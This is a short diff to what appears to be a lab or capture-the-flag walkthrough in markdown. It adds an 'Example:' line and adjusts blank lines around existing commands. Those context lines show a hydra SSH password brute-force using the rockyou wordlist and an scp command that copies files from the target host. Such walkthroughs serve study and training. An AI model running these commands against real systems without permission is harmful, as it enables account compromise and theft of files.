@@ -129,9 +129,9 @@ He begins the process using this command:
 ```shell
 hydra -l user -P /usr/share/wordlists/rockyou.txt <Windows_IP> ssh
 ```
+Example:
 
 ![](hydra.png)
-
 
 **Note**: (Don't use lower "-p" or hydra might take the whole dir as a string instead)
 
@@ -139,6 +139,8 @@ hydra -l user -P /usr/share/wordlists/rockyou.txt <Windows_IP> ssh
 ```shell
 scp admin@192.16.X.X:"C:/Users/../file" /home/.../..
 ```
+
+
 
 # Contributors
 <img src="https://avatars.githubusercontent.com/u/192026930?v=4" alt="Alt text" width="50"/> <img src="https://avatars.githubusercontent.com/u/196742361?v=4" alt="Alt text" width="50"/> <img src="https://avatars.githubusercontent.com/u/192773343?v=4" alt="Alt text" width="50"/>
